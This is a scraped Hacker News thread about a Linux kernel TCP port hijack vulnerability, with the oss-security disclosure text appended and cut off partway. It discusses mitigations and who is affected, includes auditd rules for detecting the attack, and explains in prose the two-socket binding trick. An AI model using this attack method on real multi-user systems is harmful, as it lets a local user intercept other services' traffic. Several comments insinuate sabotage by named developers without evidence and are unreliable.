@@ -1,0 +1,721 @@
+---
+post:
+  id: '50800677'
+  title: Unprivileged users can hijack TCP ports on Linux kernels since 4.11
+  url: https://www.openwall.com/lists/oss-security/2026/12/07/3
+  hn_url: https://news.ycombinator.com/item?id=50800677
+  score: 454
+  author: ''
+  posted_at: '2026-12-07T21:06:26Z'
+  fetched_at: '2026-12-08T04:02:05Z'
+  article_url: https://www.openwall.com/lists/oss-security/2026/12/07/3
+  article_fetch_status: success
+  article_fetched_at: '2026-12-08T04:02:05Z'
+  raw_comment_count: 67
+comments:
+- id: '50800921'
+  parent_id: '50800677'
+  author: x86a
+  text: 'Author&#x27;s writeup: <a href="https:&#x2F;&#x2F;agus.red&#x2F;writeups&#x2F;tcp-port-hijack&#x2F;"
+    rel="nofollow">https:&#x2F;&#x2F;agus.red&#x2F;writeups&#x2F;tcp-port-hijack&#x2F;</a>'
+  score: 0
+  posted_at: '2026-12-07T21:30:07Z'
+- id: '50800969'
+  parent_id: '50800921'
+  author: dofm
+  text: Interesting — I understand the point about no general mitigations.<p>But if
+    I read that correctly then <i>if</i> there is no downside for an individual installation
+    to listen on IPv6 as well, that looks like it stops the exploit working?
+  score: 0
+  posted_at: '2026-12-07T21:36:16Z'
+- id: '50801054'
+  parent_id: '50800969'
+  author: wolrah
+  text: "&gt; But if I read that correctly then if there is no downside for an individual
+    installation to listen on IPv6 as well, that looks like it stops the exploit working?<p>As
+    I understand it this requires a target service listening only on IPv4, leaving
+    the same port on v6 available, so there would be three obvious mitigations:<p>1.
+    Fix the service to listen on IPv6.  Even if your specific system doesn&#x27;t
+    have a v6 connection there&#x27;s no good reason for a service to not support
+    v6 overall.<p>2. Put a dummy service on the equivalent v6 ports.  If your service
+    is some ancient proprietary trash that can&#x27;t be fixed, this would block the
+    attack.<p>3. Disable v6 altogether.  Obviously the heaviest handed approach and
+    the one that actively contributes to the continued existence of other v4-only
+    garbage.  Do not do this.  It&#x27;s never the right answer."
+  score: 0
+  posted_at: '2026-12-07T21:42:57Z'
+- id: '50801069'
+  parent_id: '50800677'
+  author: dvh
+  text: 2.0.35 safe!
+  score: 0
+  posted_at: '2026-12-07T21:44:42Z'
+- id: '50801101'
+  parent_id: '50801054'
+  author: dofm
+  text: "&gt; 3. Disable v6 altogether. Obviously the heaviest handed approach and
+    the one that actively contributes to the continued existence of other v4-only
+    garbage. Do not do this. It&#x27;s never the right answer.<p>Thanks for your reply.<p>I
+    get what you mean on this last point but I think in a situation where a shared
+    machine is in practice accessible by people over IPv4, then if disabling IPv6
+    until there is a patch won&#x27;t break anything else, it might be an acceptable
+    short term mitigation until there is a kernel patch. Particularly in a relatively
+    closed community of users.<p>The reality of our new situation is that switching
+    stuff off until it can be made safe is going to happen a lot more. It&#x27;s the
+    right answer if it&#x27;s the only practical mitigation in the moment short of
+    shutting down the service."
+  score: 0
+  posted_at: '2026-12-07T21:47:50Z'
+- id: '50801115'
+  parent_id: '50800677'
+  author: bflesch
+  text: 'With these kind of bugs it&#x27;s next to impossible to discern between honest
+    mistake and planned sabotage. The security vulnerability was introduced in 2017
+    by a guy from Facebook (now Anthropic) and another US person whose email points
+    to a parked website: <a href="https:&#x2F;&#x2F;git.gitlab.arm.com&#x2F;arm-reference-solutions&#x2F;linux&#x2F;-&#x2F;commit&#x2F;637bc8bbe6c0a288a596edfdcdd5657c72a848db"
+    rel="nofollow">https:&#x2F;&#x2F;git.gitlab.arm.com&#x2F;arm-reference-solutions&#x2F;linux&#x2F;-&#x2F;c...</a><p>Kernel
+    is prime target for shenanigans.'
+  score: 0
+  posted_at: '2026-12-07T21:48:46Z'
+- id: '50801120'
+  parent_id: '50801054'
+  author: drum55
+  text: Why is disabling v6 the wrong move? As an individual it multiplies the amount
+    of configuration that needs to be correct, and by and large serves no purpose
+    because a v6 only machine is completely impossible to use in a regular way.
+  score: 0
+  posted_at: '2026-12-07T21:49:14Z'
+- id: '50801128'
+  parent_id: '50801054'
+  author: saghm
+  text: "&gt; Disable v6 altogether. Obviously the heaviest handed approach and the
+    one that actively contributes to the continued existence of other v4-only garbage.
+    Do not do this. It&#x27;s never the right answer.<p>Yeah unfortunately at least
+    where I live, it&#x27;s mostly the ISPs who are doing the heavy lifting on that
+    one. Neither my current ISP or either of my previous two gave me IPv6 access,
+    and I&#x27;m living in the largest city by population in the third most populous
+    country in the world."
+  score: 0
+  posted_at: '2026-12-07T21:50:09Z'
+- id: '50801267'
+  parent_id: '50801101'
+  author: mhitza
+  text: |-
+    In practical terms this would mostly affect unpriviledged plain-text services to be snooped on by on the same machine.<p>Ports &lt;1024 require elevated privileges (root, systemd granted capability, etc), such that based on how it is report, an unprivileged user on your system cannot hijack your webserver or ssh socket. The two most common services one would run on a server.<p>Then the fact that an attacker also needs local access in the first place.<p>edit: from the proof of concept python code<p><pre><code>    sys.exit(f&quot;port {TARGET_PORT} is a privileged port, which this &quot;
+                 f&quot;does not reach&quot;)</code></pre>
+  score: 0
+  posted_at: '2026-12-07T22:02:39Z'
+- id: '50801319'
+  parent_id: '50801115'
+  author: philips
+  text: 'I have spent a lot of time in the Kernel community in my career:<p>David
+    Miller wrote a ton of the Linux networking stack: <a href="https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;David_S._Miller"
+    rel="nofollow">https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;David_S._Miller</a><p>Josef
+    I recognize as a long-time btrfs contributor.<p>These aren&#x27;t just fly-by
+    contributions.'
+  score: 0
+  posted_at: '2026-12-07T22:07:05Z'
+- id: '50801355'
+  parent_id: '50801115'
+  author: harry8
+  text: Try David Miller&#x27;s wikipedia page instead of the parked domain?<p><a
+    href="https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;David_S._Miller" rel="nofollow">https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;David_S._Miller</a>
+  score: 0
+  posted_at: '2026-12-07T22:08:48Z'
+- id: '50801356'
+  parent_id: '50801069'
+  author: yegle
+  text: Disabling ipv6 also should work :-)
+  score: 0
+  posted_at: '2026-12-07T22:09:03Z'
+- id: '50801402'
+  parent_id: '50801356'
+  author: ale42
+  text: Disabling IPv4 too...
+  score: 0
+  posted_at: '2026-12-07T22:13:30Z'
+- id: '50801410'
+  parent_id: '50801356'
+  author: eps
+  text: Nope, it won&#x27;t. An IP4 socket bound to a device will still work as a
+    bootstrap.
+  score: 0
+  posted_at: '2026-12-07T22:14:38Z'
+- id: '50801427'
+  parent_id: '50800677'
+  author: pelzatessa
+  text: 'seems that the ports &lt; 1024 are not vulnerable to that?<p>$ python3 test.py
+    # port changed to 21<p>returns:<p>&quot;port 21 is a privileged port, which this
+    does not reach&quot;'
+  score: 0
+  posted_at: '2026-12-07T22:16:12Z'
+- id: '50801438'
+  parent_id: '50801115'
+  author: cue_the_strings
+  text: Wait until you figure out that Linus himself is compromised...
+  score: 0
+  posted_at: '2026-12-07T22:17:01Z'
+- id: '50801469'
+  parent_id: '50800677'
+  author: orliesaurus
+  text: |-
+    so an honest mistake with a huge sideeffect??<p>&gt; Impact
+    ------
+    An unprivileged user, process, or sandboxed app can hijack a port in use
+    by another process and get all of its traffic. No special configuration
+    is needed to be vulnerable. Ports using TCP and listening on 0.0.0.0 are
+    affected.
+  score: 0
+  posted_at: '2026-12-07T22:19:37Z'
+- id: '50801512'
+  parent_id: '50801128'
+  author: jmg5
+  text: entertaining way to say NYC.. kudos.
+  score: 0
+  posted_at: '2026-12-07T22:23:38Z'
+- id: '50801514'
+  parent_id: '50801469'
+  author: fhn
+  text: nothing honest about this at all. I mean, you can open your own apartment,
+    building remembers you, now you can open any apartment? Sounds pretty deliberate
+    to me.
+  score: 0
+  posted_at: '2026-12-07T22:23:42Z'
+- id: '50801580'
+  parent_id: '50801120'
+  author: elevation
+  text: "&gt; impossible to use in a regular way<p>It&#x27;s really not hard to use.
+    \ Long before LLMs, I setup an ipv6-only home lab (no local ipv4 packets) on a
+    lark.  In a couple of afternoons, I went from zero ipv6 experience to setting
+    up an OpenBSD router to support Windows, Ubuntu, Android, and iOS clients, with
+    DNS64&#x2F;NAT64 to provide access ipv4-only sites.  Well over 90% of household
+    traffic was ipv6 native.  After a couple days, I moved the household AP to the
+    new ipv6-only LAN.  My family never noticed.<p>To avoid memorizing addresses,
+    I started hosting a DNS zone and a blog from my garage.  It all worked with no
+    port forwarding, no split-horizon DNS, and no dual-stack firewall rules!  As many
+    IPs and subdomains as I wanted.  Thanks to mobile carriers, everything was accessible
+    from my phone with no VPN&#x2F;port forwarding shenanigans.  I never saw any ssh
+    login attempts in the logs.<p>Even pretty old stuff just worked in my setup; my
+    Dell laser printer from 2008 just works on IPv6 -- I did eventually firewall that
+    off from the internet just to be safe.<p>The openness and (architectural) simplicity
+    made it feel like the 90s!"
+  score: 0
+  posted_at: '2026-12-07T22:28:37Z'
+- id: '50801643'
+  parent_id: '50801120'
+  author: lmm
+  text: V6 only machines are fine. If your problem is too much configuration to manage,
+    you&#x27;re better off disabling V4, which also solves the problem.
+  score: 0
+  posted_at: '2026-12-07T22:32:36Z'
+- id: '50801649'
+  parent_id: '50801120'
+  author: kccqzy
+  text: To avoid configuring things twice, I disable v4 and use v6 exclusively. Problem
+    solved.<p>Okay I’m being flippant here. The only place that still needs to be
+    dual stack is your router where NAT64 happens. And I guess an improperly configured
+    NAT64 could allow bypassing your firewall rules.
+  score: 0
+  posted_at: '2026-12-07T22:32:59Z'
+- id: '50801666'
+  parent_id: '50801514'
+  author: cromka
+  text: How does your analogy in any way prove this was deliberate?
+  score: 0
+  posted_at: '2026-12-07T22:34:45Z'
+- id: '50801672'
+  parent_id: '50801115'
+  author: boredatoms
+  text: These are well known long term contributors
+  score: 0
+  posted_at: '2026-12-07T22:35:15Z'
+- id: '50801680'
+  parent_id: '50801438'
+  author: cromka
+  text: I mean he released it, ergo was in the know! &#x2F;s
+  score: 0
+  posted_at: '2026-12-07T22:35:55Z'
+- id: '50801704'
+  parent_id: '50801427'
+  author: georgemcbay
+  text: "&gt; seems that the ports &lt; 1024 are not vulnerable to that?<p>Haven&#x27;t
+    tested it, but I&#x27;d assume they are just as vulnerable to being hijacked <i>if</i>
+    you run the hijacker process with root privileges.<p>(Since ports &lt; 1024 require
+    root to bind to).<p>This does, of course, lessen the practical severity of the
+    bug for anything running on ports &lt; 1024 in the sense that if some attacker
+    has root access on your system you&#x27;re already hosed way beyond the scope
+    of this bug."
+  score: 0
+  posted_at: '2026-12-07T22:38:38Z'
+- id: '50801709'
+  parent_id: '50801054'
+  author: tsimionescu
+  text: Disabiling v6 doesn&#x27;t seem to address this. Per the report, you should
+    be able to obtain the same effect by binding a v4 socket on a different port on
+    a particular interface instead of 0.0.0.0, and then binding a new socket to 0.0.0.0
+    on the desired port. So you use a socket bound to lo instead of a socket bound
+    to an IPv6 address.
+  score: 0
+  posted_at: '2026-12-07T22:38:49Z'
+- id: '50801812'
+  parent_id: '50801709'
+  author: cowlevel
+  text: Wouldn&#x27;t that first one conflict with the original socket?
+  score: 0
+  posted_at: '2026-12-07T22:48:41Z'
+- id: '50801814'
+  parent_id: '50800677'
+  author: Bender
+  text: "I could see this being an issue on a shared system like a bastion or jump
+    box.  I updated my kernel to the fixed one not even realizing the bug existed.
+    \ The changelog regarding this is very terse. [1]  I do not foresee this affecting
+    most people as an initial attack vector but I could see it being a problem for
+    a handful of people once someone has a shell.  Auditd should be able to catch
+    someone playing this game.  Maybe something like:<p><pre><code>    vi &#x2F;etc&#x2F;audit&#x2F;rules.d&#x2F;cve-2026-143532.rules\n
+    \   \n    # SO_REUSEPORT setsockopt by unpriv users\n    -a always,exit -F arch=b64
+    -S setsockopt -F a1=1 -F a2=15 -F uid&gt;=1000 -F auid&gt;=1000 -k cve_2026_143532_reuseport\n
+    \   -a always,exit -F arch=b32 -S setsockopt -F a1=1 -F a2=15 -F uid&gt;=1000
+    -F auid&gt;=1000 -k cve_2026_143532_reuseport\n    \n    # step 1\n    -a always,exit
+    -F arch=b64 -S setsockopt -F a1=41 -F a2=26 -F uid&gt;=1000 -F auid&gt;=1000 -k
+    cve_2026_143532_v6only\n    -a always,exit -F arch=b32 -S setsockopt -F a1=41
+    -F a2=26 -F uid&gt;=1000 -F auid&gt;=1000 -k cve_2026_143532_v6only\n    \n    #
+    the bind\n    -a always,exit -F arch=b64 -S bind -F success=1 -F uid&gt;=1000
+    -F auid&gt;=1000 -k cve_2026_143532_bind\n    -a always,exit -F arch=b32 -S bind
+    -F success=1 -F uid&gt;=1000 -F auid&gt;=1000 -k cve_2026_143532_bind\n    \n
+    \   augenrules --load\n</code></pre>\nAssuming an org is monitoring auditd in
+    an in-house SIEM or splunk or something else and assuming unpriv users start at
+    UID 1000.  Adjust if this makes too much noise.  Maybe canary test the rules in
+    a small sub-set of servers first.<p>[1] - <a href=\"https:&#x2F;&#x2F;cdn.kernel.org&#x2F;pub&#x2F;linux&#x2F;kernel&#x2F;v6.x&#x2F;ChangeLog-6.18.67\"
+    rel=\"nofollow\">https:&#x2F;&#x2F;cdn.kernel.org&#x2F;pub&#x2F;linux&#x2F;kernel&#x2F;v6.x&#x2F;ChangeLog-6.18....</a>"
+  score: 0
+  posted_at: '2026-12-07T22:48:44Z'
+- id: '50801860'
+  parent_id: '50801704'
+  author: _ache_
+  text: Note that root user can hijack TCP socket already, so no need for a vulnerability
+    as it&#x27;s a feature of &quot;been&quot; root.<p>BUT you can be bind to port
+    &lt; 1024, then switch user (you can do it because ... yes, it&#x27;s a feature
+    of the super user), then drop root privilege. That&#x27;s what a nginx &#x2F;
+    apache do on 80 &#x2F; 443 if you configure it correctly.<p>The interesting question
+    is, in that case, is the process vulnerable to TCP port hijack. No because &lt;
+    1024 need root to bind, so the hijacker can&#x27;t hijack.<p>So yes, port &lt;
+    1024 are reserved to root is an odd very old convention but useful in our case,
+    aka, it literally save our ass here.
+  score: 0
+  posted_at: '2026-12-07T22:53:15Z'
+- id: '50801877'
+  parent_id: '50801115'
+  author: sunshowers
+  text: "&gt; With these kind of bugs it&#x27;s next to impossible to discern between
+    honest mistake and planned sabotage.<p>No it isn&#x27;t. What are you talking
+    about? This isn&#x27;t a Jia Tan situation -- both people are quite well-known."
+  score: 0
+  posted_at: '2026-12-07T22:55:11Z'
+- id: '50801906'
+  parent_id: '50800677'
+  author: mschuster91
+  text: Good lord, <i>another</i> patch-me-right-darn-now vulnerability?<p>Is there
+    any way the large distributions, the kernel and the major application developers
+    can, maybe, coordinate on a shared patchday like MS does it? It&#x27;s like one
+    new dumpster fire of patching every week now.
+  score: 0
+  posted_at: '2026-12-07T22:58:38Z'
+- id: '50801927'
+  parent_id: '50801319'
+  author: bflesch
+  text: I appreciate their contributions and please don&#x27;t interpret this as personal
+    attack on those kind souls.<p>There are many ways in which even the most honest
+    contributors can be forced to implant a backdoor into kernel code. It&#x27;s old-school
+    kompromat and pressure tactics. Maybe they were even impersonated and didn&#x27;t
+    notice due to their high volume of contributions. Also if someone is a top contributor
+    for filesystem drivers, should it raise alarms if they start &quot;optimizing&quot;
+    the network stack?<p>It&#x27;s a specific type of security risk which should be
+    discussed. It&#x27;s about improving meat space processes, because we humans are
+    the weakest link between all these machines.<p>- Is there a cutoff in bug severity
+    beyond which you are allowed to start questioning if it might be foul play?<p>-
+    For the people involved, should they be allowed to work as a pair and perform
+    four-eye review in the future?<p>- Should they be obligated to get their code
+    reviewed by more than one other person, or should they be obligated to get some
+    sort of security sign-off for every commit?<p>I&#x27;m not qualified to answer
+    any of this, but it&#x27;d be nice to know if the Linux kernel team has a structured
+    approach to this.
+  score: 0
+  posted_at: '2026-12-07T23:01:30Z'
+- id: '50801932'
+  parent_id: '50801672'
+  author: bflesch
+  text: Maybe someone impersonated them or they were forced to implant a backdoor?
+  score: 0
+  posted_at: '2026-12-07T23:02:16Z'
+- id: '50801948'
+  parent_id: '50801812'
+  author: tsimionescu
+  text: No, a socket that is bound to a NIC on port 9999 doesn&#x27;t conflict with
+    a socket bound to 0.0.0.0 on port 9999, from what I understand. The report explicitly
+    calls out SO_BINDTODEVICE  in addition to SO_IPV6ONLY as a mechanism to trigger
+    the issue, even though the PoC code only uses the latter.
+  score: 0
+  posted_at: '2026-12-07T23:04:21Z'
+- id: '50801991'
+  parent_id: '50801355'
+  author: bflesch
+  text: My focus is not on those individuals but more on the systemic security risk
+    this kind of vulnerability presents.
+  score: 0
+  posted_at: '2026-12-07T23:09:14Z'
+- id: '50802061'
+  parent_id: '50801906'
+  author: jeroenhd
+  text: Is it? It looks bad if you&#x27;ve already gotten your device hacked and are
+    relying on privileged ports maybe, but I&#x27;m not sure if this is such a critical
+    vulnerability unless you regularly run untrusted code on the same kernel your
+    critical code runs on.<p>You can&#x27;t even hijack SSH with this because of the
+    change in host keys. I think you might be able to get an HTTPS cert on a compromised
+    system and serve a website? But if you have a program doing all that, you&#x27;re
+    pretty screwed already.<p>From a technical point if view this is a pretty bad
+    lack of verification but I can&#x27;t really think of a real-world attack that
+    would warrant any sort of worry here.
+  score: 0
+  posted_at: '2026-12-07T23:17:41Z'
+- id: '50802065'
+  parent_id: '50801948'
+  author: cowlevel
+  text: It says they aren&#x27;t taking those into account when checking for conflicts,
+    but in your strategy the IP:port is already a conflict even without taking the
+    device into account.
+  score: 0
+  posted_at: '2026-12-07T23:18:09Z'
+- id: '50802115'
+  parent_id: '50800677'
+  author: josephcsible
+  text: This one doesn&#x27;t seem <i>that</i> bad, since you&#x27;re not vulnerable
+    if the legitimate service supports IPv6, and you&#x27;re not vulnerable if there&#x27;s
+    any reasons the attacker couldn&#x27;t bind to the port besides it already being
+    in use, in particular, the privilege check for ports &lt; 1024.
+  score: 0
+  posted_at: '2026-12-07T23:23:46Z'
+- id: '50802188'
+  parent_id: '50800677'
+  author: rfmoz
+  text: optimization&#x2F;complexity and worth making. OpenBSD is a good reference
+    for this case to look from.
+  score: 0
+  posted_at: '2026-12-07T23:32:19Z'
+- id: '50802268'
+  parent_id: '50800677'
+  author: gfalcao
+  text: well s*t
+  score: 0
+  posted_at: '2026-12-07T23:40:26Z'
+- id: '50802309'
+  parent_id: '50802061'
+  author: duskwuff
+  text: "&gt; You can&#x27;t even hijack SSH with this because of the change in host
+    keys.<p>And because binding to port 22 requires root privileges. Same goes for
+    HTTPS.<p>The vulnerability is only applicable to systems where there are services
+    running on ports &gt;=1024, <i>and</i> untrusted users can run code on that system.
+    In practice, that&#x27;s a pretty rare combination, and those users could potentially
+    bind to those ports anyway by snagging them after a reboot or service restart."
+  score: 0
+  posted_at: '2026-12-07T23:44:48Z'
+- id: '50802385'
+  parent_id: '50801906'
+  author: vintagedave
+  text: |-
+    &gt; 2026-11-06: bug found
+    &gt; 2026-11-11: fix posted publicly to netdev<p>I thought three months was standard responsible disclosure. Is what happened here normal?
+  score: 0
+  posted_at: '2026-12-07T23:53:28Z'
+- id: '50802468'
+  parent_id: '50801512'
+  author: eru
+  text: I had to double-check, because I wasn&#x27;t quite sure whether Indonesia
+    had overtaken the US, yet.
+  score: 0
+  posted_at: '2026-12-08T00:01:52Z'
+- id: '50802511'
+  parent_id: '50800677'
+  author: gumbo
+  text: Based on the code, it seems that the reverse also works. If victim is listening
+    on IPv6 only at [::]:port, the attacker can seed with AF_INET 0.0.0.0:port and
+    then bind dual stack [::]:port to exploit this.
+  score: 0
+  posted_at: '2026-12-08T00:06:37Z'
+- id: '50802521'
+  parent_id: '50801319'
+  author: Humans
+  text: |-
+    Having credentials doesn&#x27;t mean anything, intelligence agencies have people working in corporations across the world. We call them &quot;assets&quot;, to disregard this possibility is to deny reality.<p>&quot;Non-official cover&quot;
+     <a href="https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;Cover_(intelligence_gathering)#:~:text=citation%20needed%E2%80%8A%5D-,Non%2Dofficial%20cover,-edit" rel="nofollow">https:&#x2F;&#x2F;en.wikipedia.org&#x2F;wiki&#x2F;Cover_(intelligence_gathering)...</a>
+  score: 0
+  posted_at: '2026-12-08T00:07:28Z'
+- id: '50802665'
+  parent_id: '50800677'
+  author: RenRenJuan
+  text: tl:dr - you have to be listening on 0.0.0.0
+  score: 0
+  posted_at: '2026-12-08T00:27:09Z'
+- id: '50802672'
+  parent_id: '50800677'
+  author: RenRenJuan
+  text: 'tl-dr: u have to be listening on 0.0.0.0'
+  score: 0
+  posted_at: '2026-12-08T00:27:37Z'
+- id: '50802926'
+  parent_id: '50802468'
+  author: saghm
+  text: I looked it up first to make sure!
+  score: 0
+  posted_at: '2026-12-08T00:59:44Z'
+- id: '50803014'
+  parent_id: '50801927'
+  author: cududa
+  text: For code running critical infrastructure, particularly where there isn’t the
+    same legal liability (which in itself is a protective mechanism for quality) that
+    corporations are exposed to, a lot of these are reasonable sound proposals.
+  score: 0
+  posted_at: '2026-12-08T01:11:01Z'
+- id: '50803063'
+  parent_id: '50801643'
+  author: asdf88990
+  text: Can you describe your V6 setup? Are you using SLASC? DHCPv6? NAT66? NAT64?
+    Maybe 464XPLAT? 6in4? ds-lite?
+  score: 0
+  posted_at: '2026-12-08T01:17:25Z'
+- id: '50803074'
+  parent_id: '50801649'
+  author: asdf88990
+  text: Now imagine if IPv6 was designed so the only place you had to upgrade was
+    your router, not ALL hosts AND router.
+  score: 0
+  posted_at: '2026-12-08T01:19:42Z'
+- id: '50803105'
+  parent_id: '50802115'
+  author: scottlamb
+  text: 'Imagine what I think is a reasonably common setup: one box with a bunch of
+    services that bind to e.g. `0.0.0.0:8080` (, :8081, :8082, etc.) and expect plain
+    http with a firewall not allowing direct access from outside the box, and a proxy
+    server (caddy, envoy, nginx, whatever) accepting vhosts on port 443 and dispatching.
+    This seems to mean if one of those services has a vulnerability, it can intercept
+    traffic in plaintext for the others. Not ideal.<p>Mitigations: I&#x27;m running
+    systemd services with socket activation and `SocketBindDeny=any` now, so I don&#x27;t
+    think they&#x27;d be able to do this. For Docker stuff, I assume only host-mode
+    networking would be problematic. Also, binding to `127.0.0.1:8080` or `[::1]:8080`
+    (rather than relying on the firewall to prevent external traffic) is apparently
+    fine?<p>But way less concerning IMO than the recent remotely exploitable TCP use-after-free
+    (CVE-2026-98432).'
+  score: 0
+  posted_at: '2026-12-08T01:23:18Z'
+- id: '50803155'
+  parent_id: '50801069'
+  author: QuercusMax
+  text: Lol, that means literally every Linux I&#x27;ve ever run (RedHat 5.2 was my
+    first, and ran 2.0.36) is vulnerable
+  score: 0
+  posted_at: '2026-12-08T01:30:30Z'
+- id: '50803219'
+  parent_id: '50801514'
+  author: orliesaurus
+  text: i mean it doesnt seem like it was a backdoor added by a criminal entity so
+    to speak
+  score: 0
+  posted_at: '2026-12-08T01:37:51Z'
+- id: '50803282'
+  parent_id: '50802309'
+  author: mktemp-d
+  text: Not everyone runs SSH on port 22, and might have chosen a different port to
+    divert port scanners and is &gt; 1k
+  score: 0
+  posted_at: '2026-12-08T01:45:22Z'
+- id: '50803368'
+  parent_id: '50801267'
+  author: puddingcat
+  text: Can confirm it fails as expected (ports &lt; 1k) when tested on a vulnerable
+    system.
+  score: 0
+  posted_at: '2026-12-08T01:59:19Z'
+- id: '50803428'
+  parent_id: '50803074'
+  author: kccqzy
+  text: You could imagine. But such a design doesn’t and couldn’t exist.
+  score: 0
+  posted_at: '2026-12-08T02:08:32Z'
+- id: '50803431'
+  parent_id: '50802385'
+  author: syncsynchalt
+  text: 'When details of the vuln are already public then it can be best to publish
+    immediately, even if the public isn&#x27;t aware of the security implications
+    of the fix.<p>Presumably there were other complications that caused the fix to
+    be released when the exploit was found: perhaps they&#x27;d communicated that
+    the bug existed before realizing the security implication, perhaps someone else
+    fixed the bug and the article author noticed the security implication on reviewing
+    it. I haven&#x27;t looked at the exact details.'
+  score: 0
+  posted_at: '2026-12-08T02:08:50Z'
+- id: '50803476'
+  parent_id: '50803063'
+  author: kccqzy
+  text: 'I use SLAAC. I don’t use DHCPv6. I use NAT64. I begrudgingly use NAT66 but
+    that’s configured by Tailscale automatically when using the exit node feature.
+    And macOS configures 464XLAT for me but I don’t use it: no application I use still
+    send V4 packets requiring the OS to translate them; my Linux machines don’t configure
+    464XLAT and nothing breaks.'
+  score: 0
+  posted_at: '2026-12-08T02:14:19Z'
+- id: '50803565'
+  parent_id: '50801906'
+  author: jandrese
+  text: It seems like you need to rush out and patch right now if you run non-dual
+    stack services in the upper (&gt;1024) port range and have untrustworthy users
+    sharing your machine.<p>You should still do the fix when possible if you don&#x27;t
+    meet those criteria because it does open up some threat surface if your machine
+    does get hacked but in an unprivileged way, but this is not a hair on fire situation
+    for the majority of the population.
+  score: 0
+  posted_at: '2026-12-08T02:32:05Z'
+- id: '50803602'
+  parent_id: '50800677'
+  author: Emran-Hasan
+  text: Does this affect containers too, or is it mainly a concern for users sharing
+    the same host?
+  score: 0
+  posted_at: '2026-12-08T02:37:46Z'
+- id: '50803633'
+  parent_id: '50800677'
+  author: pdntspa
+  text: The attack process seems so simple. How is this only being caught now?
+  score: 0
+  posted_at: '2026-12-08T02:44:10Z'
+- id: '50803636'
+  parent_id: '50800677'
+  author: 5G_activated
+  text: SELinux can label network ports and enforce policy on them, perhaps that could
+    have mitigated the effect of this bug?
+  score: 0
+  posted_at: '2026-12-08T02:44:21Z'
+- id: '50803768'
+  parent_id: '50803428'
+  author: simoncion
+  text: We&#x27;re long past the point where the impossibility of such a design matters.
+    Unless you&#x27;re running very old (or very special-purpose) OSs, your hosts
+    and router were already upgraded ages ago.<p>These days, the thing standing in
+    your way is your ISP, the admin of your LAN, or both.
+  score: 0
+  posted_at: '2026-12-08T03:08:44Z'
+- id: '50803804'
+  parent_id: '50803282'
+  author: simoncion
+  text: It&#x27;s generally a bad idea to run stuff like SSH on unprivileged ports.
+    Absent the error described in TFA, &quot;all&quot; someone needs to do is to find
+    a way to crash the target service and then stand up their own copy before the
+    service manager notices and restarts it.<p>If you have more than ~1000 critical
+    services to run, you -IIRC- can adjust the range of privileged ports to give you
+    more room.
+  score: 0
+  posted_at: '2026-12-08T03:13:32Z'
+- id: '50804027'
+  parent_id: '50801069'
+  author: usedtobegood
+  text: Safe from nestea attack as well
+  score: 0
+  posted_at: '2026-12-08T03:51:34Z'
+article:
+  url: https://www.openwall.com/lists/oss-security/2026/12/07/3
+  title: 'oss-security - CVE-2026-143532: Linux TCP port hijack by unprivileged users
+    (4.11 to 7.4-rc3, any configuration)'
+  fetch_status: success
+  content: "| [![Openwall](/logo.png)](/) | |\n\n| \n\n| [Follow @Openwall on Twitter
+    for new release announcements and other news](https://twitter.com/openwall) |\n\n
+    |\n\n[[\\<prev]](2) [[next\\>]](4) [[thread-next\\>]](../../../2026/12/08/1) [[day]](.)
+    [[month]](..) [[year]](../..) [[list]](../../..)\n\n    Message-ID: <20261207201113.10424-1-juanagusnicco@gmail.com>\n
+    \   Date: Mon, 7 Dec 2026 15:11:13 -0500\n    From: Juan Agustin Niccolini <juanagusnicco@...il.com>\n
+    \   To: oss-security@...ts.openwall.com\n    Subject: CVE-2026-143532: Linux TCP
+    port hijack by unprivileged users (4.11 to 7.4-rc3, any configuration)\n    \n
+    \   Hello everyone,\n    \n    I am writing to inform you about CVE-2026-143532,
+    a vulnerability in the\n    Linux kernel TCP implementation that allows unprivileged
+    users to hijack\n    ports belonging to other users. The flaw was introduced in
+    v4.11 (2017)\n    by a performance optimization that skipped conflict checks under
+    certain\n    circumstances; the fix keeps the optimization and is available on
+    all\n    supported stable releases. A deterministic proof of concept of the\n
+    \   attack is available below. All unpatched kernels are affected no matter\n
+    \   the configuration they use.\n    \n    Impact\n    ------\n    An unprivileged
+    user, process, or sandboxed app can hijack a port in use\n    by another process
+    and get all of its traffic. No special configuration\n    is needed to be vulnerable.
+    Ports using TCP and listening on 0.0.0.0 are\n    affected.\n    \n    CVSS: 7.8
+    High - CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H\n    Source: kernel CNA -[https://git.kernel.org/pub/scm/linux/security/vulns.git/tree/cve/published/2026/CVE-2026-143532.cvss](https://git.kernel.org/pub/scm/linux/security/vulns.git/tree/cve/published/2026/CVE-2026-143532.cvss)Affected
+    versions\n    -----------------\n    Introduced in: v4.11 (2017-04-30) with commit
+    637bc8bbe6c0a288a596edfdcdd5657c72a848db\n    Fixed in: v7.4-rc4 (2026-11-22)
+    with commit f675070191f202010b010160b509a543dd232ae6\n    The fix is available
+    in the following stable releases: 6.1.194, 6.6.164, 6.12.121, 6.18.67, and 7.3.8\n
+    \   \n    Source: kernel CNA -[https://lore.kernel.org/linux-cve-announce/2026120708-CVE-2026-143532-876d@gregkh/](https://lore.kernel.org/linux-cve-announce/2026120708-CVE-2026-143532-876d@gregkh/)Mitigation\n
+    \   ----------\n    There is no general mitigation for this issue that can be
+    applied\n    without side effects. Restricting unprivileged port binding or limiting\n
+    \   which ports each service may bind can prevent exploitation, but it\n    requires
+    configuration specific to each system and may affect existing\n    services. Updating
+    the kernel is the recommended fix.\n    \n    Bug summary\n    -----------\n    When
+    a program binds a TCP port, the kernel checks the new socket\n    against every
+    socket already using that port and refuses it if they\n    would conflict. To
+    make this faster, the kernel remembers one socket on\n    the port that already
+    passed the check, and lets later SO_REUSEPORT\n    sockets that resemble it skip
+    the check entirely. That shortcut ignores\n    two socket options that decide
+    whether sockets conflict: binding to a\n    network interface (SO_BINDTODEVICE)
+    and IPv6-only mode (IPV6_V6ONLY).\n    \n    An attacker first binds a socket
+    that does not conflict with the victim,\n    for example an IPv6-only socket on
+    the same port as a service listening\n    on 0.0.0.0. The kernel accepts it and
+    remembers it. The attacker then\n    binds a second socket that does conflict
+    with the victim, and the kernel\n    accepts it without checking because it resembles
+    the first one. The\n    attacker is now listening on the victim's address and
